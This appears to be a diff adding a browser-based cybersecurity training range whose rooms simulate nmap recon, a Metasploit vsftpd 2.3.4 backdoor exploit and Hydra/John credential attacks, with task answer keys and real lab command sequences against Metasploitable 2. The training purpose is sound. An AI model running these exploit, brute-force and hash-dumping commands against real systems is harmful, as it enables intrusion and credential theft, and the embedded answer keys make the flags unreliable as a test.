@@ -1,0 +1,1305 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Range</title>
+<meta name="claude:search" content="A browser cybersecurity training range like TryHackMe. Hands-on rooms with simulated Kali and Parrot terminals for Metasploit, Hydra, John, sqlmap, Snort, Suricata, Wazuh and Ghidra, each with flags to capture and a matching real-VM lab. Dark SOC interface for students past Security+.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;700&family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+<style>
+:root {
+  --bg: #0b0e12; --bg2: #11161d; --panel: #141b23; --panel2: #1a2430; --line: #26323f;
+  --ink: #d6e0ea; --dim: #8294a6; --faint: #5a6ب; --accent: #36d399; --accent2: #2bb3ff;
+  --warn: #f4bf50; --bad: #ef5f6b; --good: #36d399; --term: #0a0d11;
+  --faint: #5a6b7d;
+  color-scheme: dark;
+}
+* { box-sizing: border-box; min-width: 0; }
+html { scroll-padding-top: 64px; }
+body { margin: 0; background: var(--bg); color: var(--ink); font: 15px/1.6 Inter, system-ui, sans-serif; -webkit-font-smoothing: antialiased; }
+a { color: var(--accent2); }
+code, kbd, .mono { font-family: "JetBrains Mono", ui-monospace, monospace; }
+kbd { background: var(--panel2); border: 1px solid var(--line); border-bottom-width: 2px; border-radius: 4px; padding: 0 5px; font-size: 12px; }
+button { font: inherit; color: inherit; cursor: pointer; background: none; border: none; }
+.btn { background: var(--panel2); border: 1px solid var(--line); border-radius: 7px; padding: 8px 14px; font-weight: 500; transition: border-color .15s, background .15s; }
+.btn:hover { border-color: #3a4a5c; background: #1e2a37; }
+.btn:focus-visible { outline: 2px solid var(--accent); outline-offset: 2px; }
+.btn.go { background: var(--accent); border-color: var(--accent); color: #042016; font-weight: 700; }
+.btn.go:hover { background: #45e0a8; }
+.btn.go:disabled { opacity: .55; cursor: wait; }
+.btn.sm { padding: 5px 10px; font-size: 13px; }
+
+
+header.top { position: sticky; top: 0; z-index: 20; display: flex; align-items: center; gap: 16px; padding: 11px 20px; background: #0d1217ee; backdrop-filter: blur(8px); border-bottom: 1px solid var(--line); }
+.logo { font-family: "JetBrains Mono", monospace; font-weight: 700; letter-spacing: 1px; color: var(--ink); display: flex; align-items: center; gap: 9px; }
+.logo .dot { width: 9px; height: 9px; border-radius: 50%; background: var(--accent); box-shadow: 0 0 10px var(--accent); }
+.logo b { color: var(--accent); }
+.top .grow { flex: 1; }
+.rank { font-size: 13px; color: var(--dim); display: flex; align-items: center; gap: 8px; }
+.rank b { color: var(--ink); }
+.rankbar { width: 90px; height: 6px; background: var(--panel2); border-radius: 3px; overflow: hidden; }
+.rankbar > i { display: block; height: 100%; background: linear-gradient(90deg, var(--accent2), var(--accent)); }
+
+main { max-width: 1280px; margin: 0 auto; padding: 22px 20px 60px; }
+
+
+.hero { border: 1px solid var(--line); border-radius: 14px; padding: 26px 28px; background: radial-gradient(130% 160% at 100% 0%, #15202c 0%, var(--bg2) 60%); position: relative; overflow: hidden; }
+.hero h1 { margin: 0 0 8px; font-size: 30px; letter-spacing: -.5px; }
+.hero p { margin: 0; color: var(--dim); max-width: 640px; }
+.hero .eyebrow { font-family: "JetBrains Mono", monospace; font-size: 12px; color: var(--accent); letter-spacing: 2px; text-transform: uppercase; margin-bottom: 10px; }
+.tracks { margin-top: 22px; }
+.track-h { display: flex; align-items: baseline; gap: 10px; margin: 26px 0 12px; }
+.track-h h2 { margin: 0; font-size: 15px; font-family: "JetBrains Mono", monospace; letter-spacing: 1px; text-transform: uppercase; color: var(--dim); }
+.track-h .ln { flex: 1; height: 1px; background: var(--line); }
+.rooms { display: grid; grid-template-columns: repeat(auto-fill, minmax(280px, 1fr)); gap: 14px; }
+.room { text-align: left; border: 1px solid var(--line); border-radius: 12px; padding: 16px; background: var(--panel); display: flex; flex-direction: column; gap: 10px; transition: transform .12s, border-color .12s; }
+.room:hover { border-color: #3a4f63; transform: translateY(-2px); }
+.room:disabled { opacity: .4; cursor: not-allowed; transform: none; }
+.room .r-top { display: flex; align-items: center; gap: 10px; }
+.room .ico { width: 34px; height: 34px; flex: none; border-radius: 8px; background: var(--panel2); display: grid; place-items: center; }
+.room .ico svg { width: 20px; height: 20px; }
+.room h3 { margin: 0; font-size: 16px; }
+.room .meta { font-size: 12px; color: var(--faint); font-family: "JetBrains Mono", monospace; }
+.room p { margin: 0; font-size: 13.5px; color: var(--dim); }
+.room .r-foot { display: flex; align-items: center; justify-content: space-between; margin-top: auto; padding-top: 8px; }
+.pill { font-size: 11px; font-family: "JetBrains Mono", monospace; padding: 3px 8px; border-radius: 999px; border: 1px solid var(--line); color: var(--dim); }
+.pill.easy { color: #6fe0b0; border-color: #275046; }
+.pill.med { color: var(--warn); border-color: #4e4121; }
+.pill.hard { color: var(--bad); border-color: #4e2a2e; }
+.pill.elite { color: #d79cff; border-color: #43305c; }
+.done-tag { font-size: 12px; color: var(--good); font-family: "JetBrains Mono", monospace; display: none; }
+.room.cleared .done-tag { display: inline; }
+.room.cleared { border-color: #275046; }
+.r-prog { font-size: 11px; color: var(--faint); font-family: "JetBrains Mono", monospace; }
+
+
+.crumb { display: flex; align-items: center; gap: 10px; font-size: 13px; color: var(--dim); margin-bottom: 16px; }
+.crumb button { color: var(--accent2); }
+.room-head { display: flex; align-items: flex-start; gap: 14px; margin-bottom: 4px; }
+.room-head .ico { width: 44px; height: 44px; border-radius: 10px; background: var(--panel2); display: grid; place-items: center; flex: none; }
+.room-head .ico svg { width: 26px; height: 26px; }
+.room-head h1 { margin: 0; font-size: 24px; }
+.room-head .sub { color: var(--dim); font-size: 14px; margin-top: 2px; }
+.layout { display: grid; grid-template-columns: minmax(0, 1fr) minmax(0, 1fr); gap: 18px; margin-top: 18px; align-items: start; }
+@media (max-width: 920px) { .layout { grid-template-columns: minmax(0, 1fr); } }
+.card { background: var(--panel); border: 1px solid var(--line); border-radius: 12px; padding: 18px 20px; margin-bottom: 16px; }
+.card h2 { margin: 0 0 10px; font-size: 13px; font-family: "JetBrains Mono", monospace; letter-spacing: 1px; text-transform: uppercase; color: var(--accent); }
+.card h3 { margin: 16px 0 4px; font-size: 15px; }
+.card p { margin: 0 0 10px; }
+.card ul, .card ol { margin: 0 0 10px; padding-left: 20px; }
+.card li { margin: 3px 0; }
+.card .muted { color: var(--dim); font-size: 13.5px; }
+.tag-row { display: flex; gap: 8px; flex-wrap: wrap; margin-bottom: 14px; }
+
+
+.tabs { display: flex; gap: 4px; border-bottom: 1px solid var(--line); margin-bottom: 0; }
+.tabs button { padding: 9px 14px; font-size: 13px; color: var(--dim); border-bottom: 2px solid transparent; margin-bottom: -1px; font-weight: 500; }
+.tabs button.on { color: var(--ink); border-bottom-color: var(--accent); }
+.tabpane { display: none; } .tabpane.on { display: block; }
+
+
+.task { border: 1px solid var(--line); border-radius: 10px; padding: 14px 16px; margin-bottom: 12px; background: var(--bg2); }
+.task.solved { border-color: #275046; background: #101d1a; }
+.task .q { font-size: 14.5px; margin-bottom: 10px; }
+.task .q .n { font-family: "JetBrains Mono", monospace; color: var(--accent); margin-right: 6px; }
+.answer-row { display: flex; gap: 8px; }
+.answer-row input { flex: 1; background: var(--term); border: 1px solid var(--line); border-radius: 7px; color: var(--ink); padding: 9px 11px; font: 14px "JetBrains Mono", monospace; }
+.answer-row input:focus { outline: none; border-color: var(--accent2); }
+.task.solved input { border-color: #2f6b55; color: var(--good); }
+.ans-msg { font-size: 12.5px; margin-top: 7px; min-height: 16px; font-family: "JetBrains Mono", monospace; }
+.ans-msg.ok { color: var(--good); } .ans-msg.no { color: var(--bad); }
+.hintbtn { font-size: 12px; color: var(--dim); text-decoration: underline; margin-top: 8px; }
+.hint { font-size: 13px; color: var(--warn); margin-top: 8px; display: none; border-left: 2px solid #4e4121; padding-left: 10px; }
+.hint.show { display: block; }
+
+
+.term-wrap { position: sticky; top: 72px; }
+.term { background: var(--term); border: 1px solid var(--line); border-radius: 12px; overflow: hidden; display: flex; flex-direction: column; height: min(72vh, 680px); }
+.term-bar { display: flex; align-items: center; gap: 8px; padding: 8px 12px; background: #0d1217; border-bottom: 1px solid var(--line); font-size: 12px; color: var(--dim); font-family: "JetBrains Mono", monospace; }
+.term-bar .dots { display: flex; gap: 5px; }
+.term-bar .dots i { width: 10px; height: 10px; border-radius: 50%; display: block; }
+.term-bar .host { margin-left: auto; }
+.term-log { flex: 1; overflow-y: auto; padding: 12px 14px; font: 13px/1.5 "JetBrains Mono", monospace; white-space: pre-wrap; word-break: break-word; }
+.term-log .cmd { color: var(--ink); } .term-log .cmd .ps { color: var(--accent); }
+.term-log .sys { color: var(--dim); }
+.term-log .ok { color: var(--good); } .term-log .warn { color: var(--warn); } .term-log .bad { color: var(--bad); } .term-log .hl { color: var(--accent2); }
+.term-in { display: flex; align-items: center; gap: 8px; padding: 8px 12px; border-top: 1px solid var(--line); background: #0d1217; }
+.term-in .ps { color: var(--accent); font: 13px "JetBrains Mono", monospace; white-space: nowrap; }
+.term-in input { flex: 1; background: none; border: none; color: var(--ink); font: 13px "JetBrains Mono", monospace; outline: none; }
+.term-tips { font-size: 12px; color: var(--faint); margin-top: 8px; font-family: "JetBrains Mono", monospace; }
+
+
+.overlay { position: fixed; inset: 0; background: #060809cc; display: none; align-items: center; justify-content: center; z-index: 40; padding: 18px; }
+.overlay.open { display: flex; }
+.dialog { background: var(--panel); border: 1px solid var(--line); border-radius: 14px; padding: 22px; width: min(820px, 100%); max-height: 88vh; overflow: auto; }
+.dialog h2 { margin: 0 0 14px; font-size: 14px; font-family: "JetBrains Mono", monospace; letter-spacing: 1px; text-transform: uppercase; color: var(--accent); }
+.row { display: flex; gap: 8px; }
+.row input { flex: 1; background: var(--term); border: 1px solid var(--line); border-radius: 7px; color: var(--ink); padding: 10px 12px; font: 15px "JetBrains Mono", monospace; }
+.key { white-space: pre-wrap; font: 12.5px/1.5 "JetBrains Mono", monospace; background: var(--term); border: 1px solid var(--line); border-radius: 8px; padding: 10px 12px; margin: 6px 0 14px; overflow-x: auto; }
+.foot { margin-top: 30px; padding-top: 16px; border-top: 1px solid var(--line); color: var(--faint); font-size: 13px; display: flex; gap: 18px; flex-wrap: wrap; align-items: center; }
+.foot button { color: var(--dim); text-decoration: underline; }
+.win-note { border: 1px solid #275046; background: #101d1a; border-radius: 10px; padding: 12px 14px; color: var(--good); font-size: 14px; margin-top: 8px; display: none; }
+.win-note.show { display: block; }
+.callout { border-left: 3px solid var(--accent2); background: #0f1a24; padding: 10px 14px; border-radius: 0 8px 8px 0; margin: 0 0 12px; font-size: 13.5px; }
+.callout.warn { border-color: var(--warn); background: #1d1808; }
+table.grid { width: 100%; border-collapse: collapse; font-size: 13px; margin: 6px 0 12px; }
+table.grid th, table.grid td { text-align: left; padding: 7px 9px; border-bottom: 1px solid var(--line); vertical-align: top; }
+table.grid th { color: var(--dim); font-weight: 500; font-family: "JetBrains Mono", monospace; font-size: 12px; }
+table.grid td.mono { font-family: "JetBrains Mono", monospace; color: var(--accent2); white-space: nowrap; }
+@media (prefers-reduced-motion: reduce) { * { transition: none !important; animation: none !important; } }
+</style>
+</head>
+<body>
+<header class="top">
+  <span class="logo"><span class="dot"></span>CSPX <b>RANGE</b></span>
+  <span class="grow"></span>
+  <span class="rank" id="rank"></span>
+  <button class="btn sm" id="homeBtn">All rooms</button>
+</header>
+<main id="app"></main>
+
+<div class="overlay" id="instrBox"><div class="dialog" id="instrBody"></div></div>
+<div class="overlay" id="infoBox"><div class="dialog" id="infoBody"></div></div>
+
+<script>
+ 
+ 
+ 
+const L = (t, c) => ({ t, c });
+const lines = (s) => String(s).replace(/^\n/, "").replace(/\n$/, "").split("\n").map((t) => L(t));
+const has = (c, ...words) => words.every((w) => c.toLowerCase().includes(w));
+const arg = (c, re) => (c.match(re) || [])[1];
+
+const ROOMS = [];
+
+ 
+ROOMS.push({
+  id: "recon", icon: "recon", title: "Recon: Know the Target", tools: "nmap · whatweb · curl",
+  tagline: "You scanned boxes for Security+. Now read a scan like an attacker and find the way in.",
+  level: "easy", host: "kali@range", target: "target: 10.10.10.5 (BONES)",
+  ps: "kali$",
+  boot: [L("Target in scope: 10.10.10.5  (lab network, isolated)", "sys"), L("Find the open services, their versions, and the soft spot. Type `help`.", "sys")],
+  help: "help · nmap 10.10.10.5 · nmap -sV -p- 10.10.10.5 · whatweb http://10.10.10.5 · curl http://10.10.10.5 · clear",
+  brief: `
+    <p>Everything downstream starts here. A scan is not a formality: the <b>versions</b> you pull back decide which exploit works later. This box is a stand-in for Metasploitable 2, the classic deliberately-vulnerable target.</p>
+    <p>Work the terminal on the right. Start wide, then pull service versions, then look at the web service by hand.</p>`,
+  concepts: `
+    <h3>The three moves</h3>
+    <ul>
+      <li><code>nmap 10.10.10.5</code> — default scan of the top 1000 ports. Fast, tells you what's listening.</li>
+      <li><code>nmap -sV -p- 10.10.10.5</code> — every port, with <b>version detection</b>. Slower, but <code>-sV</code> is what names the software.</li>
+      <li><code>curl</code> / <code>whatweb</code> — don't skip the website. Humans leave things in page source.</li>
+    </ul>
+    <div class="callout">A version number plus a search is often the whole attack. Note anything that looks old.</div>`,
+  tasks: [
+    { id: "F1", q: "Run the default scan. How many TCP ports are open?", a: ["0igd18m1781u3o"], key: "6", placeholder: "a number", hint: "Count the lines marked <code>open</code> in <code>nmap 10.10.10.5</code>." },
+    { id: "F2", q: "Pull versions. What exact version is the FTP service running?", a: ["1wva3a617h7awo"], key: "vsftpd 2.3.4", placeholder: "software x.y.z", hint: "Use <code>-sV</code>. Read the VERSION column on port 21." },
+    { id: "F3", q: "Which single service here is famous for shipping with a backdoor? (name only)", a: ["093kjkp1ox5qbn"], key: "vsftpd (2.3.4 backdoor — you'll use it in the next room)", placeholder: "service name", hint: "That FTP version. Search the version number on your own." },
+    { id: "F4", q: "Read the web root by hand. What flag is hidden in the HTML?", a: ["04muknx1kmynfb"], key: "cr{read_the_source} — in an HTML comment via curl", placeholder: "cr{...}", hint: "<code>curl http://10.10.10.5</code> and look at the comments." },
+  ],
+  sim(c) {
+    const lc = c.toLowerCase();
+    if (lc === "help") return lines(this.help);
+    if (lc === "ls") return lines("scans/  notes.txt");
+    if (lc.startsWith("whoami")) return [L("kali")];
+    if (lc.startsWith("nmap")) {
+      if (!lc.includes("10.10.10.5")) return [L("nmap: no target given. Try: nmap 10.10.10.5", "warn")];
+      const ver = lc.includes("-sv");
+      const full = lc.includes("-p-");
+      const head = [L("Starting Nmap 7.94 ( https://nmap.org )", "sys"), L("Nmap scan report for 10.10.10.5", "sys"), L("Host is up (0.00042s latency).", "sys"), L("")];
+      const rows = [
+        ["21/tcp", "ftp", "vsftpd 2.3.4"],
+        ["22/tcp", "ssh", "OpenSSH 4.7p1 Debian 8ubuntu1"],
+        ["80/tcp", "http", "Apache httpd 2.2.8 ((Ubuntu) DAV/2)"],
+        ["139/tcp", "netbios-ssn", "Samba smbd 3.X - 4.X"],
+        ["445/tcp", "microsoft-ds", "Samba smbd 3.0.20-Debian"],
+        ["3306/tcp", "mysql", "MySQL 5.0.51a-3ubuntu5"],
+      ];
+      const extra = full ? [["8180/tcp", "http", "Apache Tomcat/Coyote JSP engine 1.1"]] : [];
+      const all = rows.concat(extra);
+      const body = [L("PORT       STATE SERVICE" + (ver ? "      VERSION" : ""), "sys")];
+      for (const [p, s, v] of all) body.push(L(p.padEnd(11) + "open  " + s.padEnd(13) + (ver ? v : "")));
+      body.push(L(""), L("Service detection performed." , "sys"), L(`Nmap done: 1 IP address (1 host up) scanned`, "sys"));
+      if (full) body.push(L("Note: 7 open ports with -p-. The default top-1000 scan shows 6.", "warn"));
+      return head.concat(body);
+    }
+    if (lc.startsWith("curl")) {
+      if (!lc.includes("10.10.10.5")) return [L("curl: try curl http://10.10.10.5", "warn")];
+      return lines(`<html>
+  <head><title>BONES Corp</title></head>
+  <body>
+    <h1>Welcome to BONES Corp intranet</h1>
+    <!-- TODO: remove debug flag before launch  cr{read_the_source} -->
+    <a href="/items.php?id=1">Store</a>
+  </body>
+</html>`).map((x) => (x.t.includes("cr{") ? L(x.t, "ok") : x));
+    }
+    if (lc.startsWith("whatweb")) return lines(`http://10.10.10.5 [200 OK] Apache[2.2.8], PHP[5.2.4], Title[BONES Corp], Country[RESERVED]`);
+    if (lc.startsWith("cat notes")) return lines("Scope: 10.10.10.5 only. Don't touch anything else on the wire.");
+    return null;
+  },
+  lab: `
+    <p><b>Targets:</b> your Kali or Parrot VM, and a <b>Metasploitable 2</b> VM, both on a host-only / internal network (never bridged to the school LAN — see the Lab setup room).</p>
+    <ol>
+      <li>Find the target: <code>sudo nmap -sn 10.0.0.0/24</code> (or whatever your host-only subnet is).</li>
+      <li>Default scan: <code>nmap 10.0.0.X</code>.</li>
+      <li>Versions, all ports: <code>nmap -sV -p- -T4 10.0.0.X</code>. Save it: add <code>-oN recon.txt</code>.</li>
+      <li>Web: <code>whatweb http://10.0.0.X</code>, then open it in Firefox and view source.</li>
+    </ol>
+    <div class="callout">On Metasploitable the real FTP banner is <code>vsftpd 2.3.4</code>. Confirm the version matches before you trust an exploit — version drift is the number-one reason an exploit "mysteriously" fails.</div>
+    <p class="muted">Stretch: run <code>nmap --script vuln 10.0.0.X</code> and read what NSE flags on its own.</p>`,
+});
+
+ 
+ROOMS.push({
+  id: "msf", icon: "exploit", title: "Metasploit: First Shell", tools: "msfconsole · meterpreter",
+  tagline: "Turn that old FTP version into a root shell with the Metasploit Framework.",
+  level: "med", host: "kali@range", target: "target: 10.10.10.5",
+  promptOf(s) {
+    if (s.stage === "shell") return "root@bones:#";
+    if (s.stage === "exploit") return `msf6 exploit(unix/ftp/vsftpd_234_backdoor) >`;
+    if (s.stage === "msf") return "msf6 >";
+    return "kali$";
+  },
+  init: () => ({ stage: "kali", rhost: "" }),
+  boot: [L("Recon said: vsftpd 2.3.4 on port 21. That version shipped with a backdoor.", "sys"), L("Launch the framework with `msfconsole`, then type `help`.", "sys")],
+  help: "kali: msfconsole · in msf: search vsftpd / use <exploit> / show options / set RHOSTS 10.10.10.5 / run · in shell: whoami / cat /root/flag.txt",
+  brief: `
+    <p>The Metasploit Framework packages known exploits so you can aim and fire. Every module runs the same way: <b>use</b> it, <b>set</b> its options, <b>run</b> it.</p>
+    <p>The flow on the right is the one you'll repeat for the rest of your life in this field.</p>`,
+  concepts: `
+    <h3>The msfconsole loop</h3>
+    <ol>
+      <li><code>search vsftpd</code> — find a module.</li>
+      <li><code>use exploit/unix/ftp/vsftpd_234_backdoor</code> — select it.</li>
+      <li><code>show options</code> — see what it needs. Here: <code>RHOSTS</code> (the target).</li>
+      <li><code>set RHOSTS 10.10.10.5</code> then <code>run</code>.</li>
+    </ol>
+    <div class="callout warn">This exploit is loud and leaves obvious logs — which is exactly what you'll hunt for in the Snort and Wazuh rooms. Attack and defense are the same event from two chairs.</div>`,
+  tasks: [
+    { id: "F1", q: "What is the full module path you use to exploit this box?", a: ["0vv2itf141w8n9"], key: "exploit/unix/ftp/vsftpd_234_backdoor", placeholder: "exploit/...", hint: "<code>search vsftpd</code> lists it." },
+    { id: "F2", q: "After the exploit lands, run whoami. What account are you?", a: ["1n2lj6s1dxotse"], key: "root (the backdoor hands you a root shell directly)", placeholder: "username", hint: "Get the session first, then <code>whoami</code>." },
+    { id: "F3", q: "Read the flag in root's home directory.", a: ["1a5zqkq1wls8mc"], key: "cr{backdoor_is_the_front_door} — /root/flag.txt", placeholder: "cr{...}", hint: "<code>cat /root/flag.txt</code> once you have the shell." },
+    { id: "F4", q: "What port does this backdoor open on the target to give you the shell?", a: ["09ly8d81yd6lci"], key: "6200 (the vsftpd 2.3.4 backdoor listens on 6200/tcp)", placeholder: "a port", hint: "Watch the lines Metasploit prints as it runs." },
+  ],
+  sim(c, s) {
+    const lc = c.toLowerCase().trim();
+    if (lc === "help") return lines(this.help);
+    if (s.stage === "kali") {
+      if (lc === "msfconsole") { s.stage = "msf"; return lines(`
+       =[ metasploit v6.4.9-dev                          ]
++ -- --=[ 2420 exploits - 1245 auxiliary - 423 post       ]
++ -- --=[ 1468 payloads - 47 encoders - 11 nops           ]
+
+[*] Starting the Metasploit Framework console...`); }
+      if (lc.startsWith("whoami")) return [L("kali")];
+      return [L("Not in the framework yet. Start it with: msfconsole", "warn")];
+    }
+    if (s.stage === "shell") {
+      if (lc === "whoami" || lc === "id") { s.__reveal = 1; return lc === "id" ? [L("uid=0(root) gid=0(root) groups=0(root)", "ok")] : [L("root", "ok")]; }
+      if (has(lc, "cat", "flag")) return [L("cr{backdoor_is_the_front_door}", "ok")];
+      if (lc === "ls" || lc.startsWith("ls ")) return lines("flag.txt  .bash_history  .profile");
+      if (lc === "hostname") return [L("bones")];
+      if (lc === "pwd") return [L("/root")];
+      if (lc === "exit" || lc === "background") { s.stage = "exploit"; return [L("[*] Shell closed. Back at msf prompt.", "sys")]; }
+      return [L(lc.split(" ")[0] + ": command simulated minimally — try: whoami, cat /root/flag.txt, ls", "sys")];
+    }
+     
+    if (lc.startsWith("search")) {
+      if (lc.includes("vsftpd")) return lines(`Matching Modules
+================
+   #  Name                                  Disclosure  Rank       Check  Description
+   -  ----                                  ----------  ----       -----  -----------
+   0  exploit/unix/ftp/vsftpd_234_backdoor  2011-07-03  excellent  No     VSFTPD v2.3.4 Backdoor Command Execution`).map((x) => (x.t.includes("backdoor") ? L(x.t, "hl") : x));
+      return [L("No matching modules. Try: search vsftpd", "warn")];
+    }
+    if (lc.startsWith("use ")) {
+      if (lc.includes("vsftpd_234_backdoor")) { s.stage = "exploit"; return [L("[*] Using configured payload cmd/unix/interact", "sys"), L("msf6 exploit(unix/ftp/vsftpd_234_backdoor) selected.", "ok")]; }
+      return [L("Module not found. Use the full path from `search`.", "warn")];
+    }
+    if (lc === "show options") {
+      if (s.stage !== "exploit") return [L("No module selected. `use` one first.", "warn")];
+      return lines(`Module options (exploit/unix/ftp/vsftpd_234_backdoor):
+
+   Name    Current Setting  Required  Description
+   ----    ---------------  --------  -----------
+   RHOSTS  ${s.rhost || ""}               yes       The target host(s)
+   RPORT   21               yes       The target port`);
+    }
+    if (lc.startsWith("set rhosts")) { s.rhost = c.split(/\s+/)[2]; return [L("RHOSTS => " + s.rhost, "ok")]; }
+    if (lc === "run" || lc === "exploit") {
+      if (s.stage !== "exploit") return [L("No module selected.", "warn")];
+      if (!s.rhost) return [L("[-] RHOSTS not set. set RHOSTS 10.10.10.5", "bad")];
+      s.stage = "shell";
+      return [
+        L("[*] " + s.rhost + ":21 - Banner: 220 (vsFTPd 2.3.4)", "sys"),
+        L("[*] " + s.rhost + ":21 - USER: 331 Please specify the password.", "sys"),
+        L("[+] " + s.rhost + ":21 - Backdoor service has been spawned, handling...", "ok"),
+        L("[+] " + s.rhost + ":6200 - UID: uid=0(root) gid=0(root)", "ok"),
+        L("[*] Found shell.", "ok"),
+        L("[*] Command shell session 1 opened (10.10.10.2 -> " + s.rhost + ":6200)", "hl"),
+        L("", ""), L("You now have a shell. Try: whoami", "sys"),
+      ];
+    }
+    if (lc === "whoami") return [L("You're still at the msf prompt, not in a shell. Run the exploit first.", "warn")];
+    return null;
+  },
+  lab: `
+    <p>Same target as the recon room (Metasploitable 2), from Kali.</p>
+    <div class="key">msfconsole
+search vsftpd
+use exploit/unix/ftp/vsftpd_234_backdoor
+set RHOSTS 10.0.0.X
+run
+# you drop straight into a root shell
+whoami
+cat /root/flag.txt   # (put your own flag file here first, see below)</div>
+    <p><b>Set up a flag</b> so students have something to capture: on Metasploitable, <code>echo "cr{your_flag}" > /root/flag.txt</code>.</p>
+    <div class="callout">Try a <b>meterpreter</b> payload on a different target (e.g. a Windows 7 or Metasploitable 3 VM): <code>set PAYLOAD windows/meterpreter/reverse_tcp</code>, <code>set LHOST</code> your Kali IP, then <code>run</code>. Meterpreter gives you <code>sysinfo</code>, <code>hashdump</code>, <code>screenshot</code>, file transfer — explore it.</div>
+    <p class="muted warn">Rule of the range: these tools only ever point at machines inside your isolated lab. Scanning or exploiting anything else, including school infrastructure, is the fast way to lose the lab (and worse).</p>`,
+});
+
+ 
+ROOMS.push({
+  id: "creds", icon: "creds", title: "Credentials: Crack the Door", tools: "hydra · john · hashcat",
+  tagline: "No exploit? Guess smart. Brute-force a login, then crack the hashes behind it.",
+  level: "med", host: "kali@range", target: "target: 10.10.10.5",
+  ps: "kali$",
+  init: () => ({ sshPw: false, dumped: false }),
+  boot: [L("Goal: get a valid SSH login, then crack the password hashes you find inside.", "sys"), L("Wordlist on disk: rockyou.txt. Type `help`.", "sys")],
+  help: "help · ls · hydra -l msfadmin -P rockyou.txt ssh://10.10.10.5 · ssh msfadmin@10.10.10.5 · (after login) cat /etc/shadow · john --wordlist=rockyou.txt hashes.txt · john --show hashes.txt",
+  brief: `
+    <p>Two different jobs that people mix up:</p>
+    <ul><li><b>Hydra</b> attacks a <i>live service</i> (SSH, FTP, HTTP login) by trying many passwords over the network.</li>
+    <li><b>John</b> / <b>hashcat</b> attack <i>hashes you already have</i>, offline and fast, with no noise on the wire.</li></ul>
+    <p>Here you'll use Hydra to get in, grab the shadow file, then crack a second account offline with John.</p>`,
+  concepts: `
+    <h3>Reading a hash</h3>
+    <p>A line in <code>/etc/shadow</code> looks like <code>user:$1$salt$hash:...</code>. The <code>$1$</code> part names the algorithm (<code>$1$</code> = MD5-crypt, <code>$6$</code> = SHA-512). John auto-detects it.</p>
+    <div class="callout">rockyou.txt is the real 14-million-password leak everyone trains on. If a password is in it, these tools find it in seconds. That's the lesson for your own passwords.</div>`,
+  tasks: [
+    { id: "F1", q: "Brute-force SSH for user msfadmin. What password does Hydra find?", a: ["0vkyezd1h6gwkz"], key: "msfadmin (the default Metasploitable password)", placeholder: "password", hint: "Run the hydra line in the help. Read the [22][ssh] line." },
+    { id: "F2", q: "Log in and read /etc/shadow. Besides msfadmin, which human user has a crackable hash?", a: ["0h0z8s71otdcot"], key: "user", placeholder: "username", hint: "After <code>ssh</code>, <code>sudo cat /etc/shadow</code>. Ignore service accounts with <code>*</code> or <code>!</code>." },
+    { id: "F3", q: "Crack that user's hash with John. What is the plaintext password?", a: ["0osjkgb1ybri21"], key: "password123", placeholder: "the cracked password", hint: "Save the hash to hashes.txt, then <code>john --wordlist=rockyou.txt hashes.txt</code>." },
+    { id: "F4", q: "What hashing algorithm does the $6$ prefix mean? (name it)", a: ["1qiopuj0t1kv5p", "0rumn8a0ceu40g", "0b6vez20h95g5c"], key: "SHA-512 (sha512crypt). Accepts: sha-512, sha512", placeholder: "algorithm", hint: "$1$ = MD5, $5$ = SHA-256, $6$ = ?" },
+  ],
+  sim(c, s) {
+    const lc = c.toLowerCase().trim();
+    if (lc === "help") return lines(this.help);
+    if (lc === "ls") return lines("rockyou.txt  hashes.txt  notes.txt");
+    if (lc.startsWith("hydra")) {
+      if (!lc.includes("ssh")) return [L("hydra: specify a service, e.g. ssh://10.10.10.5", "warn")];
+      s.sshPw = true;
+      return [
+        L("Hydra v9.5 starting", "sys"),
+        L("[DATA] attacking ssh://10.10.10.5:22/", "sys"),
+        L("[DATA] max 16 tasks, ~892 login tries", "sys"),
+        L("[22][ssh] host: 10.10.10.5   login: msfadmin   password: msfadmin", "ok"),
+        L("1 of 1 target successfully completed, 1 valid password found", "ok"),
+      ];
+    }
+    if (lc.startsWith("ssh")) {
+      if (!lc.includes("msfadmin")) return [L("ssh: try ssh msfadmin@10.10.10.5", "warn")];
+      s.loggedIn = true;
+      return [L("msfadmin@10.10.10.5's password:", "sys"), L("Last login: from 10.10.10.2", "sys"), L("Logged in as msfadmin. You can sudo. Try: sudo cat /etc/shadow", "ok")];
+    }
+    if (has(lc, "cat", "shadow")) {
+      if (!s.loggedIn) return [L("Permission denied. Log in over SSH first.", "bad")];
+      s.dumped = true;
+      return lines(`root:$6$xZ9$0Hk...truncated...Qd:19000:0:99999:7:::
+daemon:*:19000:0:99999:7:::
+bin:*:19000:0:99999:7:::
+msfadmin:$6$ab$Jk2...truncated...9f:19000:0:99999:7:::
+user:$6$pepper$e2b1c9f7a...:19000:0:99999:7:::
+sys:!:19000:0:99999:7:::`).map((x) => (x.t.startsWith("user:") ? L(x.t, "hl") : x));
+    }
+    if (lc.startsWith("john")) {
+      if (lc.includes("--show")) return [L("user:password123", "ok"), L("1 password hash cracked, 0 left", "sys")];
+      if (!s.dumped) return [L("john: no hashes loaded. Save the user line to hashes.txt first.", "warn")];
+      return [
+        L("Using default input encoding: UTF-8", "sys"),
+        L("Loaded 1 password hash (sha512crypt, crypt(3) $6$ [SHA512 256/256 AVX2])", "sys"),
+        L("Proceeding with wordlist:rockyou.txt", "sys"),
+        L("password123     (user)", "ok"),
+        L("1g 0:00:00:03 DONE  — use `john --show hashes.txt` to see it again", "sys"),
+      ];
+    }
+    if (lc.startsWith("whoami")) return [L(s.loggedIn ? "msfadmin" : "kali")];
+    if (lc.startsWith("cat notes")) return lines("Reminder: $1$=MD5crypt  $5$=SHA-256  $6$=SHA-512");
+    return null;
+  },
+  lab: `
+    <p>Kali against Metasploitable 2.</p>
+    <div class="key"># 1) brute force a live SSH login
+hydra -l msfadmin -P /usr/share/wordlists/rockyou.txt ssh://10.0.0.X -t 4
+
+# 2) log in, grab hashes
+ssh msfadmin@10.0.0.X      # password: msfadmin
+sudo cat /etc/shadow > ~/shadow.txt   # copy it back to Kali (scp)
+
+# 3) crack offline
+john --wordlist=/usr/share/wordlists/rockyou.txt shadow.txt
+john --show shadow.txt</div>
+    <p>On Kali, rockyou.txt ships gzipped: <code>sudo gunzip /usr/share/wordlists/rockyou.txt.gz</code> once.</p>
